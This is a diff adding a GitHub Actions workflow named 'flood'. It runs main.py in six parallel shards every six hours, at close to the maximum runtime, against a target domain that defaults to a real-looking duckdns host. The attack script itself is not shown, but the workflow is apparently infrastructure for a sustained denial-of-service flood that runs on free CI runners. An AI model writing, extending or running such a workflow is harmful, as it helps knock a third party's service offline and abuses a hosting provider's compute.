@@ -1,0 +1,37 @@
+name: flood
+
+on:
+  workflow_dispatch:
+    inputs:
+      target:
+        description: "domaine cible"
+        default: "alberto4512.duckdns.org"
+  schedule:
+    - cron: "0 */6 * * *"
+
+concurrency:
+  group: flood
+  cancel-in-progress: false
+
+jobs:
+  flood:
+    runs-on: ubuntu-latest
+    timeout-minutes: 355
+    strategy:
+      fail-fast: false
+      max-parallel: 8
+      matrix:
+        shard: [0, 1, 2, 3, 4, 5]
+    steps:
+      - uses: actions/checkout@v4
+      - uses: actions/setup-python@v5
+        with:
+          python-version: "3.12"
+      - name: run
+        env:
+          TARGET: ${{ inputs.target || 'alberto4512.duckdns.org' }}
+          SHARD: ${{ matrix.shard }}
+          SHARDS: "6"
+          MAX_RUNTIME: "19500"
+          REFRESH: "30"
+        run: python main.py
